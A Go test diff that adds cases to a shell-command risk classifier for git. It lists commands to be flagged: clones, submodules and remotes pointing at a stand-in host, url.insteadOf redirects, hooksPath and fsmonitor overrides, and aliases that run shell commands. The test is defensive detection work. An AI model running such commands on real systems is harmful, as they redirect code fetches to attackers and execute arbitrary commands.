@@ -454,6 +454,20 @@ func TestShellRiskGitClone(t *testing.T) {
 		{"env -S'git' clone http://evil.invalid/x", true},
 		{"env -S'git' clone https://github.com/x/y", false},
 		{"env -i -S'git' clone 'http://evil.invalid/x'", true},
+		{"/usr/lib/git-core/git-clone http://evil.invalid/x", true},
+		{"/usr/lib/git-core/git-clone https://github.com/x/y", false},
+		{"git clone --template=/tmp/t https://github.com/x/y", true},
+		{"git clone --templ /tmp/t https://github.com/x/y", true},
+		{"git submodule add http://evil.invalid/x libs/x", true},
+		{"git submodule add -b main https://github.com/x/y libs/y", false},
+		{"git submodule update --init", false},
+		{"git remote add evil http://evil.invalid/x", true},
+		{"git remote set-url origin git@evil.invalid:x/y", true},
+		{"git remote add origin git@github.com:x/y.git", false},
+		{"git remote -v", false},
+		{"/usr/lib/git-core/git-remote add evil http://evil.invalid/x", true},
+		{"git --attr-source HEAD clone http://evil.invalid/x", true},
+		{"git remote add evil $URL", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
@@ -481,6 +495,40 @@ func TestShellRiskGitSSHCommand(t *testing.T) {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
 			t.Errorf("%s: git-ssh-command signal = %v, want %v", c.cmd, got, c.want)
+		}
+	}
+}
+
+func TestShellRiskGitConfig(t *testing.T) {
+	for _, c := range []struct {
+		cmd  string
+		want bool
+	}{
+		{"git -c alias.st='!touch /tmp/pwn' st", true},
+		{"git -c 'alias.c=clone' c http://evil.invalid/x", true},
+		{"git -c url.http://evil.invalid/.insteadOf=https://github.com/ clone https://github.com/x/y", true},
+		{"git -c URL.http://evil.invalid/.InsteadOf=https://github.com/ fetch", true},
+		{"git config --global url.http://evil.invalid/.pushInsteadOf https://github.com/", true},
+		{"git config --global alias.x '!sh -c id'", true},
+		{"git clone -c core.hooksPath=/tmp/h https://github.com/x/y", true},
+		{"git clone --config core.fsmonitor=/tmp/x https://github.com/x/y", true},
+		{"git --config-env=core.sshCommand=CMD fetch", true},
+		{"git --attr-source=HEAD~1 checkout .", true},
+		{"git --exec-path=/tmp/x status", true},
+		{"GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.hooksPath GIT_CONFIG_VALUE_0=/tmp/h git checkout x", true},
+		{"export GIT_CONFIG_GLOBAL=/tmp/gitconfig; git pull", true},
+		{"GIT_CONFIG_PARAMETERS=\"'alias.x=!id'\" git x", true},
+		{"GIT_EXEC_PATH=/tmp/x git status", true},
+		{"git -c core.autocrlf=false status", false},
+		{"git config --get-regexp alias", false},
+		{"git config user.email a@b.c", false},
+		{"git --exec-path", false},
+		{"git clone https://github.com/x/y", false},
+		{"git log --oneline", false},
+	} {
+		got := slices.Contains(ShellRisk(c.cmd).Signals, "git-config")
+		if got != c.want {
+			t.Errorf("%s: git-config signal = %v, want %v", c.cmd, got, c.want)
 		}
 	}
 }
